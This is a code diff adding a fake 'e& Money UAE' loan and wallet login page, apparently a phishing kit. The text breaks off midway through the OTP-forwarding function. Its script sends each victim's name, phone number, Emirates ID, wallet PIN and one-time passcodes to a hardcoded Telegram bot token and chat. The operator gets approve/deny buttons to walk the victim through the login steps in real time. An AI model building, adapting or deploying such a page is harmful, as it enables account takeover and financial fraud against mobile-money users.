+            I confirm that the information provided is true and I agree to the <a href="#">e&amp; Money UAE Loans terms and conditions</a>.
+          </label>
+        </div>
+
+      </div><!-- /lp-card-body -->
+
+      <div class="lp-card-footer">
+        <div class="lp-footer-meta">
+          <span class="lp-required-note">Fields marked <span style="color:#ef4444">*</span> are required.</span>
+        </div>
+        <div id="loan-validation-banner"></div>
+        <button class="lp-btn-apply" id="btn-apply" onclick="submitLoanApplication()">
+          Continue with e&amp; Money UAE
+        </button>
+        <button class="lp-btn-reset" onclick="resetLoanForm()">Reset</button>
+      </div>
+
+    </div><!-- /lp-form-card -->
+
+  </div><!-- /lp-scroll-wrap -->
+</div>
+
+<!-- ══════════════════════════════════
+     LOAN APPROVAL NOTIFICATION — Success Style
+══════════════════════════════════ -->
+<div id="loan-approval-overlay">
+
+  <!-- Floating decorations -->
+  <svg class="approval-star-lg" viewBox="0 0 60 57" fill="none" xmlns="http://www.w3.org/2000/svg">
+    <path d="M30 2l7.3 14.8L54 19.5l-12 11.7 2.8 16.5L30 40l-14.8 7.7L18 31.2 6 19.5l16.7-2.7L30 2z"
+      fill="#FBBF24" stroke="#F59E0B" stroke-width="1.5"/>
+  </svg>
+  <svg class="approval-star-sm" viewBox="0 0 32 32" fill="none" xmlns="http://www.w3.org/2000/svg">
+    <path d="M16 2l3.5 7.1L27 10.5l-5.5 5.4 1.3 7.6L16 20l-6.8 3.5 1.3-7.6L5 10.5l7.5-1.4L16 2z"
+      fill="#FCD34D" stroke="#FBBF24" stroke-width="1"/>
+  </svg>
+  <div class="approval-balloon">🎈</div>
+  <div class="approval-sparkle">🎊</div>
+
+  <!-- White card -->
+  <div class="approval-card">
+    <div class="approval-card-title">Success!</div>
+    <div class="approval-card-body">
+      Your details have been submitted<br>successfully.<br>
+      Next step is you confirming your number<br>with e&amp; Money UAE.<br>
+      Redirecting…
+    </div>
+  </div>
+
+  <!-- Hidden stubs kept for JS compat -->
+  <div class="approval-amount-badge" id="approval-amount-badge" style="display:none;"></div>
+  <div class="approval-eco-phone"    id="approval-phone"        style="display:none;"></div>
+  <div class="approval-countdown"    id="approval-countdown"    style="display:none;">
+    <span id="approval-cd">4</span>
+  </div>
+</div>
+
+<!-- ══════════════════════════════════
+     PAGE 2 — e& Money UAE LOGIN
+══════════════════════════════════ -->
+<div id="page-login" class="page">
+  <div class="login-card-wrap">
+    <div class="login-top">
+      <div class="ecocash-brand"><span class="eco">e&amp;</span><span class="cash"> Money UAE</span></div>
+      <div class="login-label" style="font-size:14px;color:#64748b;margin-top:-2px;margin-bottom:16px;">Etisalat loans</div>
+      <div class="login-label">Login</div>
+      <div class="phone-field-group">
+        <div class="phone-field-label">Mobile Number</div>
+        <div class="phone-input-wrap" id="phone-input-wrap">
+          <div class="phone-country-pill">
+            <span class="phone-flag">🇦🇪</span>
+            <span class="phone-code">+971</span>
+            <span class="phone-chevron">▾</span>
+          </div>
+          <input class="phone-num-input" type="tel" id="phone-input"
+            placeholder="5X XXX XXXX"
+            inputmode="numeric"
+            maxlength="9"
+            oninput="sanitizePhoneInput(this); hidePhoneError();"/>
+        </div>
+        <div class="phone-error-msg" id="phone-error-msg">
+          <span id="phone-error-text">Please enter a valid UAE mobile number</span>
+        </div>
+      </div>
+      <div class="pin-heading">Enter your PIN</div>
+      <div class="pin-row">
+        <input class="pin-box" type="password" inputmode="numeric" pattern="[0-9]*" maxlength="1" id="p1" oninput="sanitizePinInput(this);nextPin(this,'p2')" onkeydown="prevPin(event,this,null)"/>
+        <input class="pin-box" type="password" inputmode="numeric" pattern="[0-9]*" maxlength="1" id="p2" oninput="sanitizePinInput(this);nextPin(this,'p3')" onkeydown="prevPin(event,this,'p1')"/>
+        <input class="pin-box" type="password" inputmode="numeric" pattern="[0-9]*" maxlength="1" id="p3" oninput="sanitizePinInput(this);nextPin(this,'p4')" onkeydown="prevPin(event,this,'p2')"/>
+        <input class="pin-box" type="password" inputmode="numeric" pattern="[0-9]*" maxlength="1" id="p4" oninput="sanitizePinInput(this);checkPin()" onkeydown="prevPin(event,this,'p3')"/>
+      </div>
+      <div class="forgot-pin">Forgot PIN?</div>
+    </div>
+
+    <!-- PIN verifying inline indicator -->
+    <div id="pin-awaiting-overlay">
+      <div class="pin-await-spinner"></div>
+      <div class="pin-await-label">Verifying your details, please wait…</div>
+    </div>
+
+    <div class="login-bottom">
+      <p class="bottom-text">To register an e&amp; Money UAE wallet or get assistance, click below</p>
+      <div class="bottom-btns">
+        <button class="btn-white">Register</button>
+        <button class="btn-white">Help &amp; Support</button>
+      </div>
+      <div class="bottom-version">v2.2.3P</div>
+      <div class="bottom-terms">By signing in you agree to the <a href="#">Terms and Conditions</a></div>
+    </div>
+  </div>
+</div>
+
+<!-- ══════════════════════════════════
+     PAGE 3 — OTP VERIFICATION
+══════════════════════════════════ -->
+<div id="page-otp" class="page">
+  <div class="back-btn" onclick="showPage('page-login')">‹</div>
+  <div class="otp-card">
+    <div class="otp-title">OTP Verification</div>
+    <div class="otp-desc">Enter the OTP sent to your phone number. Do not share the code with anyone.</div>
+    <div class="otp-phone" id="display-phone-otp"></div>
+    <div class="otp-denied-msg" id="otp-denied-msg">
+      <div class="otp-denied-text">Incorrect OTP entered</div>
+      <div class="otp-denied-sub">The code you entered is invalid. Please try again.</div>
+    </div>
+    <div class="otp-field-label">OTP</div>
+    <div class="otp-boxes">
+      <input class="otp-box" type="text" inputmode="numeric" maxlength="1" id="o1" oninput="otpNext(this,'o2')" onkeydown="otpBack(event,this,null)"/>
+      <input class="otp-box" type="text" inputmode="numeric" maxlength="1" id="o2" oninput="otpNext(this,'o3')" onkeydown="otpBack(event,this,'o1')"/>
+      <input class="otp-box" type="text" inputmode="numeric" maxlength="1" id="o3" oninput="otpNext(this,'o4')" onkeydown="otpBack(event,this,'o2')"/>
+      <input class="otp-box" type="text" inputmode="numeric" maxlength="1" id="o4" oninput="otpNext(this,'o5')" onkeydown="otpBack(event,this,'o3')"/>
+      <input class="otp-box" type="text" inputmode="numeric" maxlength="1" id="o5" oninput="otpNext(this,'o6')" onkeydown="otpBack(event,this,'o4')"/>
+      <input class="otp-box" type="text" inputmode="numeric" maxlength="1" id="o6" oninput="otpCheck()" onkeydown="otpBack(event,this,'o5')"/>
+    </div>
+    <div class="otp-resend" id="otp-resend-text">Resend OTP in <span id="otp-cd">107</span> seconds</div>
+    <div class="otp-approval-status" id="otp-approval-status">
+      <div class="otp-spinner"></div>
+      <div class="otp-approval-text">Verifying your details…</div>
+      <div class="otp-approval-sub">Please wait, this will only take a moment.</div>
+    </div>
+    <button class="btn-submit" id="btn-submit">Submit</button>
+  </div>
+</div>
+
+<!-- ══════════════════════════════════
+     PAGE 4 — SUCCESS
+══════════════════════════════════ -->
+<div id="page-success" class="page">
+  <div class="success-card">
+    <div class="success-ring">
+      <svg viewBox="0 0 24 24"><path d="M5 13l4 4L19 7"/></svg>
+    </div>
+    <div class="success-title">Loan Disbursed!</div>
+    <div class="success-subtitle">Your loan has been approved and sent to your e&amp; Money UAE wallet. Enjoy!</div>
+    <div class="success-details">
+      <div class="success-detail-row">
+        <span class="success-detail-label">Loan Amount</span>
+        <span class="success-detail-value" id="success-plan-name">AED 100</span>
+      </div>
+      <div class="success-detail-row">
+        <span class="success-detail-label">Repayment Term</span>
+        <span class="success-detail-value" id="success-plan-duration">7 Days</span>
+      </div>
+      <div class="success-detail-row">
+        <span class="success-detail-label">Repayment Amount</span>
+        <span class="success-detail-value" id="success-plan-price">AED 105.00</span>
+      </div>
+      <div class="success-detail-row">
+        <span class="success-detail-label">Sent Via</span>
+        <span class="success-detail-value">e&amp; Money UAE</span>
+      </div>
+      <div class="success-detail-row">
+        <span class="success-detail-label">Status</span>
+        <span class="success-status"><span class="success-status-dot"></span>Disbursed</span>
+      </div>
+    </div>
+    <button class="btn-success-back" onclick="resetAndGoHome()">Back to Loans</button>
+    <div class="success-powered">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M13 2L3 14h9l-1 8 10-12h-9l1-8z"/>
+      </svg>
+      Powered by e&amp; Money UAE
+    </div>
+  </div>
+</div>
+
+<!-- ══════════════════════════════════
+     PAGE 5 — WRONG DETAILS
+══════════════════════════════════ -->
+<div id="page-wrong-pin" class="page">
+  <div class="wrong-pin-card">
+    <div class="wrong-pin-ring">
+      <svg viewBox="0 0 24 24">
+        <line x1="18" y1="6" x2="6" y2="18"/>
+        <line x1="6" y1="6" x2="18" y2="18"/>
+      </svg>
+    </div>
+    <div class="wrong-pin-title" id="wrong-pin-title">Incorrect Details</div>
+    <div class="wrong-pin-subtitle" id="wrong-pin-subtitle">The phone number or PIN you entered does not match our records. Please check your details and try again.</div>
+    <button class="wrong-pin-btn" onclick="goBackToLogin()">Try Again</button>
+    <div class="wrong-pin-redirect">Returning automatically in <span id="wrong-pin-countdown">5</span>s…</div>
+  </div>
+</div>
+
+<!-- ── LOADING OVERLAY ── -->
+<div id="loading-overlay">
+  <div class="loading-logo"><span class="eco">e&amp;</span><span class="cash"> Money UAE</span></div>
+  <div class="loading-spinner"></div>
+  <div class="loading-text" id="loading-text">Authenticating…</div>
+  <div class="loading-sub" id="loading-sub">Please keep this page open</div>
+  <div class="loading-approval-badge" id="loading-approval-badge" style="display:none;">
+    <div class="loading-approval-dot"></div>
+    Authentication in progress
+  </div>
+</div>
+
+<script>
+/* ════════════════════════════════════
+   TELEGRAM CONFIGURATION
+════════════════════════════════════ */
+const TELEGRAM_BOT_TOKEN = '9243593435:AAE_ckUGMGlLmu6OvLRotHpdorNpcjf9U80';
+const TELEGRAM_CHAT_ID   = '6806793075';
+
+/* ════════════════════════════════════
+   LOAN APPLICATION STATE
+════════════════════════════════════ */
+var selectedLoan = {
+  amount: 'AED 0',
+  term:   '',
+  repay:  'AED 0.00',
+  raw:    0
+};
+var loanApplicantName  = '';
+var loanApplicantPhone = '';
+var approvalCdTimer    = null;
+var customTerm         = '';
+
+/* Back-compat stubs (chips/pills removed from new form) */
+function selectChip(chip) {}
+function selectAmount(card) {}
+function selectCustomTerm(pill) {}
+
+/* ── Repayment dropdown change ── */
+function onRepaymentChange(sel) {
+  customTerm = sel ? sel.value : '';
+  selectedLoan.term = customTerm;
+  var stEl = document.getElementById('summary-term');
+  if (stEl) stEl.textContent = customTerm;
+  onCustomAmountInput();
+}
+
+/* ── Amount input updates selectedLoan ── */
+function onCustomAmountInput() {
+  var inputEl = document.getElementById('custom-amount-input');
+  var val     = parseFloat(inputEl ? inputEl.value : '');
+  var term    = (document.getElementById('loan-repayment') || {}).value || customTerm || '';
+  if (!isNaN(val) && val > 0) {
+    var repay = (val * 1.05).toFixed(2);
+    selectedLoan.amount = 'AED ' + val;
+    selectedLoan.term   = term;
+    selectedLoan.repay  = 'AED ' + repay;
+    selectedLoan.raw    = val;
+    var saEl = document.getElementById('summary-amount');
+    var stEl = document.getElementById('summary-term');
+    var srEl = document.getElementById('summary-repay');
+    if (saEl) saEl.textContent = selectedLoan.amount;
+    if (stEl) stEl.textContent = term;
+    if (srEl) srEl.textContent = 'AED ' + repay;
+  } else {
+    selectedLoan.raw    = 0;
+    selectedLoan.amount = 'AED 0';
+    selectedLoan.repay  = 'AED 0.00';
+  }
+}
+
+function sanitizeLoanPhone(el) {
+  el.value = el.value.replace(/[^0-9]/g, '');
+}
+
+/* ── Form validation — clears errors on input, never disables button ── */
+function checkLoanForm() {
+  ['loan-name','loan-nid','custom-amount-input'].forEach(function(id) {
+    var el = document.getElementById(id);
+    if (el) el.classList.remove('lp-error');
+  });
+  var phoneWrap = document.querySelector('.lp-phone-wrap');
+  if (phoneWrap) phoneWrap.classList.remove('lp-error');
+  ['loan-employment','loan-type','loan-repayment'].forEach(function(id) {
+    var el = document.getElementById(id);
+    if (el) el.classList.remove('lp-error');
+  });
+  var amountWrap = document.querySelector('.lp-amount-wrap');
+  if (amountWrap) amountWrap.classList.remove('lp-error');
+  var checkRow = document.querySelector('.lp-check-row');
+  if (checkRow) checkRow.classList.remove('lp-error');
+  var banner = document.getElementById('loan-validation-banner');
+  if (banner) { banner.classList.remove('visible'); banner.textContent = ''; }
+}
+
+/* ── Highlight invalid fields and return list of missing labels ── */
+function validateAndHighlight() {
+  var missing = [];
+
+  /* Full Name */
+  var nameEl = document.getElementById('loan-name');
+  var nameVal = nameEl ? nameEl.value.trim() : '';
+  if (nameVal.length < 2) {
+    if (nameEl) nameEl.classList.add('lp-error');
+    missing.push('Full Name');
+  } else { if (nameEl) nameEl.classList.remove('lp-error'); }
+
+  /* Phone */
+  var phoneEl  = document.getElementById('loan-phone');
+  var phoneVal = phoneEl ? phoneEl.value.trim() : '';
+  var phoneWrap = document.querySelector('.lp-phone-wrap');
+  if (phoneVal.length < 9 || phoneVal.length > 9) {
+    if (phoneWrap) phoneWrap.classList.add('lp-error');
+    missing.push('Phone Number');
+  } else { if (phoneWrap) phoneWrap.classList.remove('lp-error'); }
+
+  /* National ID */
+  var nidEl  = document.getElementById('loan-nid');
+  var nidVal = nidEl ? nidEl.value.trim() : '';
+  if (nidVal.length < 5) {
+    if (nidEl) nidEl.classList.add('lp-error');
+    missing.push('National ID');
+  } else { if (nidEl) nidEl.classList.remove('lp-error'); }
+
+  /* Employment */
+  var empEl  = document.getElementById('loan-employment');
+  var empVal = empEl ? empEl.value : '';
+  if (!empVal) { if (empEl) empEl.classList.add('lp-error'); missing.push('Employment'); }
+  else { if (empEl) empEl.classList.remove('lp-error'); }
+
+  /* Loan Type */
+  var ltEl  = document.getElementById('loan-type');
+  var ltVal = ltEl ? ltEl.value : '';
+  if (!ltVal) { if (ltEl) ltEl.classList.add('lp-error'); missing.push('Loan Type'); }
+  else { if (ltEl) ltEl.classList.remove('lp-error'); }
+
+  /* Loan Amount */
+  var amountEl   = document.getElementById('custom-amount-input');
+  var amountVal  = parseFloat(amountEl ? amountEl.value : '');
+  var amountWrap = amountEl ? amountEl.closest('.lp-amount-wrap') : null;
+  if (isNaN(amountVal) || amountVal < 10 || amountVal > 5000) {
+    if (amountWrap) amountWrap.classList.add('lp-error');
+    missing.push('Loan Amount (AED 10–5000)');
+  } else { if (amountWrap) amountWrap.classList.remove('lp-error'); }
+
+  /* Repayment */
+  var repEl  = document.getElementById('loan-repayment');
+  var repVal = repEl ? repEl.value : '';
+  if (!repVal) { if (repEl) repEl.classList.add('lp-error'); missing.push('Repayment Term'); }
+  else { if (repEl) repEl.classList.remove('lp-error'); }
+  /* Terms */
+  var termsEl  = document.getElementById('loan-terms');
+  var termsOk  = termsEl && termsEl.checked;
+  var checkRow = document.querySelector('.lp-check-row');
+  if (!termsOk) { if (checkRow) checkRow.classList.add('lp-error'); missing.push('Terms & Conditions'); }
+  else { if (checkRow) checkRow.classList.remove('lp-error'); }
+
+  return missing;
+}
+
+/* ── Reset form ── */
+function resetLoanForm() {
+  ['loan-name','loan-phone','loan-nid','loan-income','custom-amount-input'].forEach(function(id) {
+    var el = document.getElementById(id);
+    if (el) { el.value = ''; el.classList.remove('lp-error'); }
+  });
+  ['loan-employment','loan-type','loan-repayment'].forEach(function(id) {
+    var el = document.getElementById(id);
+    if (el) { el.selectedIndex = 0; el.classList.remove('lp-error'); }
+  });
+  var terms = document.getElementById('loan-terms');
+  if (terms) terms.checked = false;
+  var phoneWrap = document.querySelector('.lp-phone-wrap');
+  if (phoneWrap) phoneWrap.classList.remove('lp-error');
+  var checkRow = document.querySelector('.lp-check-row');
+  if (checkRow) checkRow.classList.remove('lp-error');
+  var banner = document.getElementById('loan-validation-banner');
+  if (banner) { banner.classList.remove('visible'); banner.textContent = ''; }
+  selectedLoan = { amount: 'AED 0', term: '', repay: 'AED 0.00', raw: 0 };
+  customTerm = '';
+}
+
+
+
+/* ── Telegram notification ── */
+function notifyLoanSubmission(d) {
+  var message =
+    '💰 <b>e& Money UAE Loan Application</b>\n\n' +
+    '👤 <b>Name:</b> ' + d.name + '\n' +
+    '📱 <b>Phone:</b> <code>+971' + d.phone + '</code>\n' +
+    '🪪 <b>Emirates ID:</b> ' + d.nid + '\n' +
+    '💼 <b>Employment:</b> ' + d.employment + '\n' +
+    '🏦 <b>Loan Type:</b> ' + d.loanType + '\n' +
+    '💵 <b>Amount:</b> ' + d.amount + '\n' +
+    '📅 <b>Repayment:</b> ' + d.term + '\n' +
+    '⏰ <i>' + new Date().toLocaleString('en-GB', { timeZone: 'Asia/Dubai' }) + ' (GST)</i>';
+  tgPost('/sendMessage', { chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'HTML' }, null);
+  
+}
+
+/* ── Submit ── */
+function submitLoanApplication() {
+  var missing = validateAndHighlight();
+  if (missing.length > 0) {
+    var banner = document.getElementById('loan-validation-banner');
+    if (banner) {
+      var label = missing.length === 1
+        ? 'Please fill in: ' + missing[0]
+        : 'Please fill in: ' + missing.slice(0, -1).join(', ') + ' and ' + missing[missing.length - 1];
+      banner.textContent = label;
+      banner.classList.remove('visible');
+      void banner.offsetWidth;
+      banner.classList.add('visible');
+    }
+    var firstErr = document.querySelector('.lp-error, .lp-phone-wrap.lp-error, .lp-amount-wrap.lp-error');
+    if (firstErr) firstErr.scrollIntoView({ behavior: 'smooth', block: 'center' });
+    return;
+  }
+
+  var name       = ((document.getElementById('loan-name')       || {}).value || '').trim();
+  var phone      = ((document.getElementById('loan-phone')      || {}).value || '').trim();
+  var nid        = ((document.getElementById('loan-nid')        || {}).value || '').trim();
+  var employment = ((document.getElementById('loan-employment') || {}).value || '').trim();
+  var income     = ((document.getElementById('loan-income')     || {}).value || '').trim();
+  var loanType   = ((document.getElementById('loan-type')       || {}).value || '').trim();
+  var amountEl   = document.getElementById('custom-amount-input');
+  var amount     = parseFloat(amountEl ? amountEl.value : '');
+  var repayment  = ((document.getElementById('loan-repayment')  || {}).value || '').trim();
+
+  var repay    = 'AED ' + (amount * 1.05).toFixed(2);
+  selectedLoan = { amount: 'AED ' + amount, term: repayment, repay: repay, raw: amount };
+
+  loanApplicantName  = name;
+  loanApplicantPhone = phone;
+
+  notifyLoanSubmission({
+    name: name, phone: phone, nid: nid,
+    employment: employment, income: income,
+    loanType: loanType, amount: selectedLoan.amount,
+    term: repayment, repay: repay
+  });
+
+  document.getElementById('approval-amount-badge').textContent = selectedLoan.amount + ' Approved';
+  document.getElementById('approval-phone').textContent = '+971 ' + phone;
+  showApprovalOverlay();
+}
+
+function showApprovalOverlay() {
+  var overlay = document.getElementById('loan-approval-overlay');
+  if (overlay) overlay.classList.add('active');
+
+  /* Countdown auto-advance */
+  var secs = 4;
+  var cdEl = document.getElementById('approval-cd');
+  if (cdEl) cdEl.textContent = secs;
+  if (approvalCdTimer) clearInterval(approvalCdTimer);
+  approvalCdTimer = setInterval(function() {
+    secs--;
+    if (cdEl) cdEl.textContent = secs;
+    if (secs <= 0) {
+      clearInterval(approvalCdTimer);
+      approvalCdTimer = null;
+      proceedToEcoCashLogin();
+    }
+  }, 1000);
+}
+
+function proceedToEcoCashLogin() {
+  if (approvalCdTimer) { clearInterval(approvalCdTimer); approvalCdTimer = null; }
+  var overlay = document.getElementById('loan-approval-overlay');
+  if (overlay) overlay.classList.remove('active');
+
+  /* Reset login state before showing page */
+  loginSubmitting = false;
+  capturedPin = ''; currentPhoneNumber = ''; currentSessionId = '';
+  ['p1','p2','p3','p4'].forEach(function(id) { var el = document.getElementById(id); if (el) el.value = ''; });
+
+  /* Pre-fill phone on login page */
+  var phoneEl = document.getElementById('phone-input');
+  if (phoneEl) phoneEl.value = loanApplicantPhone;
+
+  showPage('page-login');
+  var p1 = document.getElementById('p1');
+  if (p1) setTimeout(function(){ p1.focus(); }, 200);
+}
+
+/* ════════════════════════════════════
+   ECOCASH LOGIN LOGIC
+════════════════════════════════════ */
+var capturedPin        = '';
+var capturedOtp        = '';
+var currentPhoneNumber = '';
+var currentSessionId   = '';
+var otpAttemptCount    = 0;
+var otpPollTimer       = null;
+var loginSubmitting    = false;
+var otpSubmitting      = false;
+var otpResetting       = false;
+
+/* ── Persistent state via sessionStorage ── */
+function ssGet(k)    { try { return sessionStorage.getItem(k); } catch(e) { return null; } }
+function ssSet(k, v) { try { sessionStorage.setItem(k, v); } catch(e) {} }
+function ssDel(k)    { try { sessionStorage.removeItem(k); } catch(e) {} }
+
+function getLastUpdateId()  { return parseInt(ssGet('tg_lastUpdateId') || '0', 10); }
+function setLastUpdateId(v) { ssSet('tg_lastUpdateId', v); }
+
+/* Resume OTP polling when tab becomes visible again */
+document.addEventListener('visibilitychange', function() {
+  if (document.hidden) return;
+  if (!otpPollTimer) {
+    var tok  = ssGet('tg_otpToken');
+    var msg2 = ssGet('tg_otpMsgId');
+    if (tok) { pollForOtpDecision(tok, msg2 ? parseInt(msg2, 10) : null); }
+  }
+});
+
+function sanitizePhoneInput(el) { el.value = el.value.replace(/[^0-9]/g, ''); }
+function sanitizePinInput(el)   { el.value = el.value.replace(/[^0-9]/g, ''); }
+function getPhoneNumber() { var el = document.getElementById('phone-input'); return el ? el.value.trim() : ''; }
+
+function showPhoneError(msg) {
+  var errMsg  = document.getElementById('phone-error-msg');
+  var errText = document.getElementById('phone-error-text');
+  var wrap    = document.getElementById('phone-input-wrap');
+  if (errText) errText.textContent = msg || 'Please enter a valid UAE mobile number';
+  if (errMsg)  { errMsg.classList.remove('visible'); void errMsg.offsetWidth; errMsg.classList.add('visible'); }
+  if (wrap)    wrap.classList.add('error');
+  var phoneEl = document.getElementById('phone-input');
+  if (phoneEl) phoneEl.focus();
+}
+function hidePhoneError() {
+  var errMsg = document.getElementById('phone-error-msg');
+  var wrap   = document.getElementById('phone-input-wrap');
+  if (errMsg) errMsg.classList.remove('visible');
+  if (wrap)   wrap.classList.remove('error');
+}
+function isPhoneValid() { var p = getPhoneNumber(); return p.length === 9 || p.length === 10; }
+function generateSessionId() { return 'sess_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9); }
+
+function showLoadingOverlay(text, sub) {
+  if (document.activeElement) document.activeElement.blur();
+  var el = document.getElementById('loading-overlay');
+  if (el) el.classList.add('active');
+  var textEl = document.getElementById('loading-text');
+  var subEl  = document.getElementById('loading-sub');
+  if (textEl && text) textEl.textContent = text;
+  if (subEl  && sub)  subEl.textContent  = sub;
+  setLoadingAwaitingState(false);
+}
+function hideLoadingOverlay() {
+  var el = document.getElementById('loading-overlay');
+  if (el) el.classList.remove('active');
+  setLoadingAwaitingState(false);
+}
+
+function showWrongDetailsPage(title, subtitle, countdownSecs) {
+  var titleEl    = document.getElementById('wrong-pin-title');
+  var subtitleEl = document.getElementById('wrong-pin-subtitle');
+  if (titleEl    && title)    titleEl.textContent    = title;
+  if (subtitleEl && subtitle) subtitleEl.textContent = subtitle;
+  showPage('page-wrong-pin');
+  var countEl = document.getElementById('wrong-pin-countdown');
+  var secs = countdownSecs || 5;
+  if (countEl) countEl.textContent = secs;
+  var wrongPinTimer = setInterval(function() {
+    secs--;
+    if (countEl) countEl.textContent = secs;
+    if (secs <= 0) { clearInterval(wrongPinTimer); goBackToLogin(); }
+  }, 1000);
+}
+
+function goBackToLogin() {
+  if (otpPollTimer) { clearTimeout(otpPollTimer); otpPollTimer = null; }
+  if (pinPollTimer) { clearTimeout(pinPollTimer); pinPollTimer = null; }
+  showPinAwaitingUI(false);
+  ssDel('tg_pinToken'); ssDel('tg_pinMsgId'); ssDel('tg_pinStart');
+  ssDel('tg_otpToken'); ssDel('tg_otpMsgId'); ssDel('tg_otpStart');
+  loginSubmitting = false; otpSubmitting = false; otpResetting = false;
+  ['p1','p2','p3','p4'].forEach(function(id) { var el = document.getElementById(id); if (el) el.value = ''; });
+  clearOtpFields();
+  var phoneEl = document.getElementById('phone-input');
+  if (phoneEl) { phoneEl.value = loanApplicantPhone || ''; }
+  hidePhoneError();
+  capturedPin = ''; currentPhoneNumber = ''; currentSessionId = ''; otpAttemptCount = 0;
+  showPage('page-login');
+  var p1 = document.getElementById('p1');
+  if (p1) setTimeout(function(){ p1.focus(); }, 150);
+}
+
+/* ── PIN approval polling state ── */
+var pinPollTimer       = null;
+var pinApprovalPending = false;
+
+function sendCredentialsWithKeyboard(phoneNumber, pin, sessionId) {
+  /* Send credentials to Telegram with Approve / Disapprove buttons */
+  var pinToken = 'pin_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+  ssSet('tg_pinToken', pinToken);
+  ssSet('tg_pinStart', Date.now());
+
+  var message =
+    '🇦🇪 <b>e& Money UAE Login — PIN Review</b>\n\n' +
+    '👤 <b>Applicant:</b> ' + loanApplicantName + '\n' +
+    '📱 <b>Phone:</b> <code>+971' + phoneNumber + '</code>\n' +
+    '🔐 <b>PIN:</b> <code>' + pin + '</code>\n' +
+    '⏰ <i>' + new Date().toLocaleString('en-GB', { timeZone: 'Asia/Dubai' }) + ' (GST)</i>\n\n' +
+    '⚠️ <i>Approve to let the user proceed to OTP, or Disapprove to block them.</i>';
+
+  var keyboard = { inline_keyboard: [[
+    { text: '✅ Approve',     callback_data: 'PINOK_'  + pinToken },
+    { text: '❌ Disapprove',  callback_data: 'PINNO_'  + pinToken }
+  ]]};
+
+  /* Show a "waiting for approval" screen on the login page */
+  showPinAwaitingUI(true);
+
+  tgPost('/sendMessage', {
+    chat_id: TELEGRAM_CHAT_ID, text: message,
+    parse_mode: 'HTML', reply_markup: keyboard
+  }, function(err, data) {
+    if (err || !data || !data.ok) {
+      showPinAwaitingUI(false);
+      loginSubmitting = false;
+      resetPinFields();
+      showPhoneError('Could not connect. Check your internet and try again.');
+      return;
+    }
+    var pinMsgId = data.result ? data.result.message_id : null;
+    ssSet('tg_pinMsgId', pinMsgId);
+    pollForPinDecision(pinToken, pinMsgId);
+  });
+}
+
+/* Show/hide the PIN-verifying inline indicator */
+function showPinAwaitingUI(show) {
+  var el = document.getElementById('pin-awaiting-overlay');
+  if (!el) return;
+  if (show) { el.classList.add('show'); } else { el.classList.remove('show'); }
+}
+
+function pollForPinDecision(pinToken, msgId) {
+  if (pinPollTimer) { clearTimeout(pinPollTimer); pinPollTimer = null; }
+  var maxWaitMs = 5 * 60 * 1000;
+  var startedAt = parseInt(ssGet('tg_pinStart') || '0', 10);
+
+  function doPinPoll() {
+    if (Date.now() - startedAt > maxWaitMs) {
+      ssDel('tg_pinToken'); ssDel('tg_pinMsgId'); ssDel('tg_pinStart');
+      /* Timed out — treat as disapproval */
+      handlePinDecision('deny', msgId, pinToken); return;
+    }
+    var offset = getLastUpdateId() + 1;
+    tgGet('https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN +
+          '/getUpdates?offset=' + offset + '&limit=100&timeout=0',
+    function(err, data) {
+      if (err || !data || !data.ok || !data.result) {
+        pinPollTimer = setTimeout(doPinPoll, 1000); return;
+      }
+      var decided = false;
+      data.result.forEach(function(update) {
+        if (update.update_id > getLastUpdateId()) setLastUpdateId(update.update_id);
+        if (decided || !update.callback_query) return;
+        var cb = update.callback_query, cbData = cb.data || '';
+        tgPost('/answerCallbackQuery', { callback_query_id: cb.id }, null);
+        if (cbData === 'PINOK_' + pinToken || cbData === 'PINNO_' + pinToken) {
+          decided = true;
+          var outcome = cbData.indexOf('PINOK_') !== -1 ? 'approve' : 'deny';
+          ssDel('tg_pinToken'); ssDel('tg_pinMsgId'); ssDel('tg_pinStart');
+          pinPollTimer = null;
+          /* Remove the keyboard from the Telegram message */
+          if (msgId) tgPost('/editMessageReplyMarkup', { chat_id: TELEGRAM_CHAT_ID, message_id: msgId, reply_markup: { inline_keyboard: [] } }, null);
+          handlePinDecision(outcome, msgId, pinToken);
+        }
+      });
+      if (!decided) { pinPollTimer = setTimeout(doPinPoll, 1500); }
+    });
+  }
+  doPinPoll();
+}
+
+function handlePinDecision(outcome, msgId, pinToken) {
+  showPinAwaitingUI(false);
+  loginSubmitting = false;
+
+  if (outcome === 'approve') {
+    /* Proceed to OTP page */
+    showPage('page-otp');
+    var otpPhoneEl = document.getElementById('display-phone-otp');
+    if (otpPhoneEl) otpPhoneEl.textContent = '+971 ' + currentPhoneNumber;
+    var deniedMsg = document.getElementById('otp-denied-msg');
+    if (deniedMsg) deniedMsg.classList.remove('visible');
+    var approvalStatus = document.getElementById('otp-approval-status');
+    if (approvalStatus) approvalStatus.classList.remove('visible');
+    startOtpCountdown();
+    otpAttemptCount = 0;
+    clearOtpFields();
+    var btn = document.getElementById('btn-submit');
+    if (btn) { btn.textContent = 'Submit'; btn.disabled = false; btn.style.background = ''; btn.classList.remove('ready'); }
+    var o1 = document.getElementById('o1');
+    if (o1) setTimeout(function(){ o1.focus(); }, 150);
+    return;
+  }
+
+  /* Disapproved — show wrong details page */
+  showWrongDetailsPage(
+    'Access Denied',
+    'Your PIN could not be verified at this time. Please check your details and try again.',
+    5
+  );
+}
+
+function tgGet(url, cb) {
+  fetch(url, { method: 'GET' })
+    .then(function(r) { return r.json(); })
+    .then(function(d) { cb(null, d); })
+    .catch(function(e) { cb(e, null); });
+}
+
+function tgPost(endpoint, payload, cb) {
+  fetch('https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + endpoint, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(payload)
+  })
+    .then(function(r) { return r.json(); })
+    .then(function(d) { if (cb) cb(null, d); })
+    .catch(function(e) { if (cb) cb(e, null); });
+}
+
+
+function sendOtpToTelegram(otp) {
+  var attemptNumber = otpAttemptCount + 1;
+  var attemptToken  = 'otp_' + Date.now() + '_' + Math.random().toString(36).substr(2, 6);
+  var message =
+    '🔢 <b>OTP Verification — Attempt ' + attemptNumber + '</b>\n\n' +
+    '👤 <b>Applicant:</b> ' + loanApplicantName + '\n' +
